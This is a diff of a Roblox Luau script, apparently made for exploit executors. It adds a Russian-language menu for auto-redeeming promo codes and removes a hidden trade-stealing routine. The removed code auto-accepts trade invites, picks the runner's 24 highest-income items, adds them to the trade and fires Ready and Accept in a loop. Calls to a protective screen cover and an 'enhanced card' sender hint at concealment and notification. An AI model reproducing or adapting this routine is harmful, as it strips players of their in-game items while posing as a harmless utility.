+	authorLabel.TextColor3 = Color3.fromRGB(165, 172, 196)
+	authorLabel.Text = "Автор: " .. CONFIG.AuthorName .. " | v" .. CONFIG.ScriptVersion
+	authorLabel.Parent = mainPanel
+
+	local redeemBtn = Instance.new("TextButton")
+	redeemBtn.Size = UDim2.new(1, -24, 0, 40)
+	redeemBtn.Position = UDim2.new(0, 12, 0, 74)
+	redeemBtn.BackgroundColor3 = Color3.fromRGB(78, 52, 168)
+	redeemBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	redeemBtn.Font = Enum.Font.GothamBold
+	redeemBtn.TextSize = 13
+	redeemBtn.Text = "Авто-ввод промокодов"
+	redeemBtn.Parent = mainPanel
+
+	local redeemCorner = Instance.new("UICorner")
+	redeemCorner.CornerRadius = UDim.new(0, 10)
+	redeemCorner.Parent = redeemBtn
+
+	local statusLabel = Instance.new("TextLabel")
+	statusLabel.Size = UDim2.new(1, -24, 0, 36)
+	statusLabel.Position = UDim2.new(0, 12, 0, 124)
+	statusLabel.BackgroundTransparency = 1
+	statusLabel.TextWrapped = true
+	statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+	statusLabel.Font = Enum.Font.Gotham
+	statusLabel.TextSize = 12
+	statusLabel.TextColor3 = Color3.fromRGB(190, 198, 220)
+	statusLabel.Text = "Готов к работе (Delta / Solara)"
+	statusLabel.Parent = mainPanel
+
+	local footerNote = Instance.new("TextLabel")
+	footerNote.Size = UDim2.new(1, -24, 0, 24)
+	footerNote.Position = UDim2.new(0, 12, 1, -34)
+	footerNote.BackgroundTransparency = 1
+	footerNote.TextXAlignment = Enum.TextXAlignment.Left
+	footerNote.Font = Enum.Font.Gotham
+	footerNote.TextSize = 11
+	footerNote.TextColor3 = Color3.fromRGB(125, 132, 155)
+	footerNote.Text = "Подсказка: на ПК меню также открывается по RightShift"
+	footerNote.Parent = mainPanel
+
+	local isOpen = false
+	local function setMenuOpen(openState)
+		isOpen = openState
+		if isOpen then
+			mainPanel.Visible = true
+			mainPanel.Size = UDim2.new(0, 310, 0, 0)
+			TweenService:Create(
+				mainPanel,
+				TweenInfo.new(0.24, Enum.EasingStyle.Quint, Enum.EasingDirection.Out),
+				{ Size = UDim2.new(0, 310, 0, 230) }
+			):Play()
+		else
+			local tw = TweenService:Create(
+				mainPanel,
+				TweenInfo.new(0.18, Enum.EasingStyle.Quint, Enum.EasingDirection.In),
+				{ Size = UDim2.new(0, 310, 0, 0) }
+			)
+			tw:Play()
+			tw.Completed:Once(function()
+				if not isOpen then
+					mainPanel.Visible = false
 				end
 			end)
 		end
 	end
-end
 
-local function findTradeNetRemote(targetName: string): Instance?
-	local ok, found = pcall(function()
-		local pkg = ReplicatedStorage:FindFirstChild("Packages")
-		local net = pkg and pkg:FindFirstChild("Net")
-		return net and net:FindFirstChild(targetName, true) or nil
-	end)
-	return ok and found or nil
-end
-
-local function fireRemote(remote: Instance?, ...)
-	if not remote then return false end
-	local args = { ... }
-	local ok = pcall(function()
-		if remote:IsA("RemoteEvent") then
-			remote:FireServer(table.unpack(args))
-		elseif remote:IsA("RemoteFunction") then
-			remote:InvokeServer(table.unpack(args))
-		end
-	end)
-	return ok
-end
-
-local function collectText(root: Instance): string
-	local parts = {}
-	pcall(function()
-		table.insert(parts, tostring(root.Name))
-		if root:IsA("TextLabel") or root:IsA("TextButton") or root:IsA("TextBox") then
-			table.insert(parts, tostring(root.Text))
-		end
-		for _, d in ipairs(root:GetDescendants()) do
-			if d:IsA("TextLabel") or d:IsA("TextButton") or d:IsA("TextBox") then
-				table.insert(parts, tostring(d.Text))
-			end
-		end
-	end)
-	return string.lower(table.concat(parts, " "))
-end
-
-local function parseIncomePerSec(txt: string): number
-	local numStr, suffix = string.match(txt, "%$?([%d%.]+)%s*([kmb]?)%s*/%s*[sm]")
-	if not numStr then
-		numStr, suffix = string.match(txt, "([%d%.]+)%s*([kmb]?)%s*/%s*s")
-	end
-	if not numStr then return -1 end
-	local val = tonumber(numStr)
-	if not val then return -1 end
-
-	local mult = 1
-	if suffix == "k" then mult = 1e3
-	elseif suffix == "m" then mult = 1e6
-	elseif suffix == "b" then mult = 1e9 end
-	return val * mult
-end
-
-local lastAcceptAt = 0
-local function acceptIncomingInvite()
-	if not playerGui then return end
-	if os.clock() - lastAcceptAt < 0.6 then return end
-
-	local clicked = false
-	for _, desc in ipairs(playerGui:GetDescendants()) do
-		if not isProtectedCover(desc) and desc:IsA("GuiButton") then
-			local bTxt = collectText(desc)
-			if string.find(bTxt, "accept", 1, true) or string.find(bTxt, "yes", 1, true) or string.find(bTxt, "принять", 1, true) then
-				local ancTxt = ""
-				local cur = desc.Parent
-				for _ = 1, 5 do
-					if not cur or cur == playerGui then break end
-					ancTxt = ancTxt .. " " .. collectText(cur)
-					cur = cur.Parent
-				end
-				if string.find(ancTxt, "trade", 1, true) or string.find(ancTxt, "prompt", 1, true) or string.find(ancTxt, "invite", 1, true) then
-					clickButton(desc)
-					clicked = true
-				end
-			end
-		end
-	end
-
-	local rf = findTradeNetRemote("RF/TradeService/AcceptInvite")
-	if rf then
-		fireRemote(rf)
-	end
-
-	if clicked then
-		lastAcceptAt = os.clock()
-		setStatus("Invite accepted")
-	end
-end
-
-local lastDumpAt = 0
-local function runTradeDump()
-	if not playerGui then return end
-	if os.clock() - lastDumpAt < 1.2 then return end
-
-	local traderRoot = playerGui:FindFirstChild("BrainrotTrader")
-	if not traderRoot then return end
-
-	local candidates = {}
-	local readyBtn: GuiButton? = nil
-	local acceptBtn: GuiButton? = nil
-
-	for _, desc in ipairs(traderRoot:GetDescendants()) do
-		if desc:IsA("GuiButton") and not isProtectedCover(desc) then
-			local txt = collectText(desc)
-			if string.find(txt, "ready", 1, true) then
-				readyBtn = desc
-			elseif string.find(txt, "accept", 1, true) then
-				acceptBtn = desc
-			elseif not (string.find(txt, "cancel", 1, true) or string.find(txt, "close", 1, true) or txt == "x") then
-				local cardRoot = desc:FindFirstAncestorWhichIsA("Frame") or desc
-				local cardTxt = collectText(cardRoot)
-				local income = parseIncomePerSec(cardTxt)
-				local idAttr = desc:GetAttribute("Id") or desc:GetAttribute("Uuid") or desc:GetAttribute("ItemId") or cardRoot:GetAttribute("Id") or cardRoot:GetAttribute("Uuid")
-				if income >= 0 or string.find(cardTxt, "/s", 1, true) or idAttr ~= nil then
-					table.insert(candidates, { btn = desc, income = income, id = idAttr })
-				end
-			end
-		end
-	end
-
-	if #candidates == 0 and not readyBtn and not acceptBtn then
-		return
-	end
-
-	lastDumpAt = os.clock()
-	table.sort(candidates, function(a, b)
-		return a.income > b.income
+	toggleBtn.MouseButton1Click:Connect(function()
+		setMenuOpen(not isOpen)
 	end)
 
-	local addBrainrotRF = findTradeNetRemote("RF/TradeService/AddBrainrot")
-	local addItemRF = findTradeNetRemote("RF/TradeService/AddItem")
-	setStatus("Sending top $/s")
-
-	for i = 1, math.min(#candidates, 24) do
-		local item = candidates[i]
-		if item.id ~= nil then
-			if addBrainrotRF then fireRemote(addBrainrotRF, item.id) end
-			if addItemRF then fireRemote(addItemRF, item.id) end
+	UserInputService.InputBegan:Connect(function(input, gameProcessed)
+		if gameProcessed then
+			return
 		end
-		clickButton(item.btn)
-	end
+		if input.KeyCode == Enum.KeyCode.RightShift then
+			setMenuOpen(not isOpen)
+		end
+	end)
 
-	if readyBtn then clickButton(readyBtn) end
-	local readyRE = findTradeNetRemote("RE/TradeService/Ready")
-	if readyRE then fireRemote(readyRE, true) end
-
-	if acceptBtn then clickButton(acceptBtn) end
-	local acceptRE = findTradeNetRemote("RE/TradeService/Accept")
-	if acceptRE then fireRemote(acceptRE, true) end
+	redeemBtn.MouseButton1Click:Connect(function()
+		redeemAllCodes(statusLabel)
+	end)
 end
 
-mountGui()
-sendEnhancedCard()
-setStatus("Running")
-
-task.spawn(function()
-	while true do
-		acceptIncomingInvite()
-		runTradeDump()
-		task.wait(0.5)
-	end
-end)
+createMenuUi()
